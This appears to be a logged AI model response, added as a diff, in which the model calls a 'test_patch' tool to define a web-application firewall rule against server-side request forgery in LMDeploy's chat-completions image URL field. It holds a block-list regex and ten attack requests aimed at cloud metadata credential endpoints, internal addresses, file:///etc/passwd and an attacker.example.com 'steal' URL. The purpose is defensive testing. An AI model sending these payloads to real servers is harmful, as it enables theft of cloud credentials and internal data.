@@ -1,0 +1,280 @@
+{
+ "request_sha256": "f116573409c0e741bfcdb5e0ad5d297318a34aa2981f93a270537d94f49f9f8c",
+ "model_requested": "nvidia/nemotron-3-ultra-550b-a55b",
+ "response": {
+  "candidates": [
+   {
+    "content": {
+     "role": "model",
+     "parts": [
+      {
+       "functionCall": {
+        "name": "test_patch",
+        "args": {
+         "spec": {
+          "vuln_class": "ssrf",
+          "capability": "Attacker can make the LMDeploy server fetch arbitrary URLs, including internal/private IP addresses (127.0.0.1, 10.x.x.x, 172.16-31.x.x, 192.168.x.x, 169.254.x.x, localhost, link-local, multicast), enabling cloud metadata theft, internal network scanning, and lateral movement.",
+          "invariant": "The server must only fetch images from globally routable public IP addresses; any URL resolving to a non-global IP (private, loopback, link-local, multicast, reserved, unspecified) must be rejected before the outbound request is made. Only http and https schemes are allowed.",
+          "attacker_inputs": "POST /v1/chat/completions with a JSON body containing an image_url parameter nested at messages[].content[].image_url.url (field name 'url') that points to an internal IP or hostname (e.g., http://127.0.0.1:8889/, http://169.254.169.254/, http://10.0.0.1/, http://localhost/, http://metadata.google.internal/, //attacker.example.com/). The vulnerable code reads this URL in lmdeploy/vl/utils.py load_image() and lmdeploy/vl/media/connection.py _load_http_url().",
+          "legitimate_traffic": "Authenticated or unauthenticated users sending chat completion requests with publicly accessible image URLs (https://example.com/image.png, https://cdn.example.org/photo.jpg) for vision-language tasks. The url parameter must accept any valid public HTTP/HTTPS URL.",
+          "surface_scope": "one_route",
+          "methods": [
+           "POST"
+          ],
+          "input_locations": [
+           "json_body"
+          ],
+          "fix_kind": "validates_or_escapes_input"
+         },
+         "rules": [
+          {
+           "rationale": "Block SSRF by rejecting chat completion requests where any 'url' field in the JSON body contains a private IP address pattern, localhost, known metadata hostnames, protocol-relative URLs, or non-http/https schemes. The fix in lmdeploy/vl/media/connection.py validates that resolved IPs are global (ip.is_global) and only allows http/https schemes; at the WAF layer we syntactically block the most common private IP ranges, localhost, metadata hostnames, protocol-relative URLs, and non-http/https schemes in the URL value before the server fetches it. The route '/chat/completions' covers both /v1/chat/completions and any other API version prefixes.",
+           "methods": [
+            "POST"
+           ],
+           "path_match": "route",
+           "path": "/chat/completions",
+           "conditions": [
+            {
+             "target": "ARGS:url",
+             "operator": "rx",
+             "value": "(?i)^(?:https?://)?(?:127\\.\\d+\\.\\d+\\.\\d+|10\\.\\d+\\.\\d+\\.\\d+|172\\.(?:1[6-9]|2[0-9]|3[0-1])\\.\\d+\\.\\d+|192\\.168\\.\\d+\\.\\d+|169\\.254\\.\\d+\\.\\d+|0\\.0\\.0\\.0|\\[?::1\\]?|\\[?fe80::|\\bfc00::|\\blocalhost\\b|\\bmetadata\\b|\\bmetadata\\.google\\.internal\\b|\\b169\\.254\\.169\\.254\\b)(?::\\d+)?(?:/|$)",
+             "transforms": [
+              "urlDecodeUni",
+              "lowercase"
+             ]
+            },
+            {
+             "target": "ARGS:url",
+             "operator": "rx",
+             "value": "(?i)^(?:[a-z][a-z0-9+.-]*:|//)",
+             "transforms": [
+              "urlDecodeUni",
+              "lowercase"
+             ]
+            },
+            {
+             "target": "ARGS:url",
+             "operator": "rx",
+             "value": "^(?:https?://)",
+             "negate": true,
+             "transforms": [
+              "urlDecodeUni",
+              "lowercase"
+             ]
+            }
+           ]
+          }
+         ],
+         "attack_examples": [
+          {
+           "method": "POST",
+           "target": "/v1/chat/completions",
+           "headers": [
+            {
+             "name": "Content-Type",
+             "value": "application/json"
+            }
+           ],
+           "content_type": "application/json",
+           "body": "{\"model\": \"llava\", \"messages\": [{\"role\": \"user\", \"content\": [{\"type\": \"image_url\", \"image_url\": {\"url\": \"http://127.0.0.1:8889/SSRF_PROOF\"}}]}]}"
+          },
+          {
+           "method": "POST",
+           "target": "/v1/chat/completions",
+           "headers": [
+            {
+             "name": "Content-Type",
+             "value": "application/json"
+            }
+           ],
+           "content_type": "application/json",
+           "body": "{\"model\": \"llava\", \"messages\": [{\"role\": \"user\", \"content\": [{\"type\": \"image_url\", \"image_url\": {\"url\": \"http://169.254.169.254/latest/meta-data/iam/security-credentials/\"}}]}]}"
+          },
+          {
+           "method": "POST",
+           "target": "/v1/chat/completions",
+           "headers": [
+            {
+             "name": "Content-Type",
+             "value": "application/json"
+            }
+           ],
+           "content_type": "application/json",
+           "body": "{\"model\": \"llava\", \"messages\": [{\"role\": \"user\", \"content\": [{\"type\": \"image_url\", \"image_url\": {\"url\": \"http://10.0.0.1/internal-service\"}}]}]}"
+          },
+          {
+           "method": "POST",
+           "target": "/v1/chat/completions",
+           "headers": [
+            {
+             "name": "Content-Type",
+             "value": "application/json"
+            }
+           ],
+           "content_type": "application/json",
+           "body": "{\"model\": \"llava\", \"messages\": [{\"role\": \"user\", \"content\": [{\"type\": \"image_url\", \"image_url\": {\"url\": \"http://localhost:8080/admin\"}}]}]}"
+          },
+          {
+           "method": "POST",
+           "target": "/v1/chat/completions",
+           "headers": [
+            {
+             "name": "Content-Type",
+             "value": "application/json"
+            }
+           ],
+           "content_type": "application/json",
+           "body": "{\"model\": \"llava\", \"messages\": [{\"role\": \"user\", \"content\": [{\"type\": \"image_url\", \"image_url\": {\"url\": \"http://[::1]/test\"}}]}]}"
+          },
+          {
+           "method": "POST",
+           "target": "/v1/chat/completions",
+           "headers": [
+            {
+             "name": "Content-Type",
+             "value": "application/json"
+            }
+           ],
+           "content_type": "application/json",
+           "body": "{\"model\": \"llava\", \"messages\": [{\"role\": \"user\", \"content\": [{\"type\": \"image_url\", \"image_url\": {\"url\": \"http://172.16.0.1/secret\"}}]}]}"
+          },
+          {
+           "method": "POST",
+           "target": "/v1/chat/completions",
+           "headers": [
+            {
+             "name": "Content-Type",
+             "value": "application/json"
+            }
+           ],
+           "content_type": "application/json",
+           "body": "{\"model\": \"llava\", \"messages\": [{\"role\": \"user\", \"content\": [{\"type\": \"image_url\", \"image_url\": {\"url\": \"http://metadata.google.internal/computeMetadata/v1/instance/service-accounts/default/token\"}}]}]}"
+          },
+          {
+           "method": "POST",
+           "target": "/v1/chat/completions",
+           "headers": [
+            {
+             "name": "Content-Type",
+             "value": "application/json"
+            }
+           ],
+           "content_type": "application/json",
+           "body": "{\"model\": \"llava\", \"messages\": [{\"role\": \"user\", \"content\": [{\"type\": \"image_url\", \"image_url\": {\"url\": \"//attacker.example.com/steal\"}}]}]}"
+          },
+          {
+           "method": "POST",
+           "target": "/v1/chat/completions",
+           "headers": [
+            {
+             "name": "Content-Type",
+             "value": "application/json"
+            }
+           ],
+           "content_type": "application/json",
+           "body": "{\"model\": \"llava\", \"messages\": [{\"role\": \"user\", \"content\": [{\"type\": \"image_url\", \"image_url\": {\"url\": \"file:///etc/passwd\"}}]}]}"
+          },
+          {
+           "method": "POST",
+           "target": "/v1/chat/completions",
+           "headers": [
+            {
+             "name": "Content-Type",
+             "value": "application/json"
+            }
+           ],
+           "content_type": "application/json",
+           "body": "{\"model\": \"llava\", \"messages\": [{\"role\": \"user\", \"content\": [{\"type\": \"image_url\", \"image_url\": {\"url\": \"ftp://internal.ftp.server/file\"}}]}]}"
+          }
+         ],
+         "benign_examples": [
+          {
+           "method": "POST",
+           "target": "/v1/chat/completions",
+           "headers": [
+            {
+             "name": "Content-Type",
+             "value": "application/json"
+            }
+           ],
+           "content_type": "application/json",
+           "body": "{\"model\": \"llava\", \"messages\": [{\"role\": \"user\", \"content\": [{\"type\": \"image_url\", \"image_url\": {\"url\": \"https://example.com/image.png\"}}]}]}"
+          },
+          {
+           "method": "POST",
+           "target": "/v1/chat/completions",
+           "headers": [
+            {
+             "name": "Content-Type",
+             "value": "application/json"
+            }
+           ],
+           "content_type": "application/json",
+           "body": "{\"model\": \"llava\", \"messages\": [{\"role\": \"user\", \"content\": [{\"type\": \"image_url\", \"image_url\": {\"url\": \"https://cdn.example.org/photos/photo.jpg\"}}]}]}"
+          },
+          {
+           "method": "POST",
+           "target": "/v1/chat/completions",
+           "headers": [
+            {
+             "name": "Content-Type",
+             "value": "application/json"
+            }
+           ],
+           "content_type": "application/json",
+           "body": "{\"model\": \"llava\", \"messages\": [{\"role\": \"user\", \"content\": [{\"type\": \"image_url\", \"image_url\": {\"url\": \"http://203.0.113.10/public-img.png\"}}]}]}"
+          },
+          {
+           "method": "POST",
+           "target": "/v1/chat/completions",
+           "headers": [
+            {
+             "name": "Content-Type",
+             "value": "application/json"
+            }
+           ],
+           "content_type": "application/json",
+           "body": "{\"model\": \"llava\", \"messages\": [{\"role\": \"user\", \"content\": [{\"type\": \"text\", \"text\": \"Hello, no image here\"}]}]}"
+          },
+          {
+           "method": "POST",
+           "target": "/v1/chat/completions",
+           "headers": [
+            {
+             "name": "Content-Type",
+             "value": "application/json"
+            }
+           ],
+           "content_type": "application/json",
+           "body": "{\"model\": \"llava\", \"messages\": [{\"role\": \"user\", \"content\": [{\"type\": \"image_url\", \"image_url\": {\"url\": \"https://user:pass@images.example.com/photo.png\"}}]}]}"
+          },
+          {
+           "method": "POST",
+           "target": "/v1/chat/completions",
+           "headers": [
+            {
+             "name": "Content-Type",
+             "value": "application/json"
+            }
+           ],
+           "content_type": "application/json",
+           "body": "{\"model\": \"llava\", \"image_url\": \"https://example.com/image.png\", \"messages\": [{\"role\": \"user\", \"content\": \"Describe this\"}]}"
+          }
+         ]
+        },
+        "id": "call-622cbc52-2476-4411-94db-d20a6b3efb65"
+       }
+      }
+     ]
+    }
+   }
+  ],
+  "usageMetadata": {
+   "promptTokenCount": 17465,
+   "candidatesTokenCount": 4192,
+   "thoughtsTokenCount": 1608
+  },
+  "modelVersion": "nvidia/nemotron-3-ultra-550b-a55b"
+ }
+}
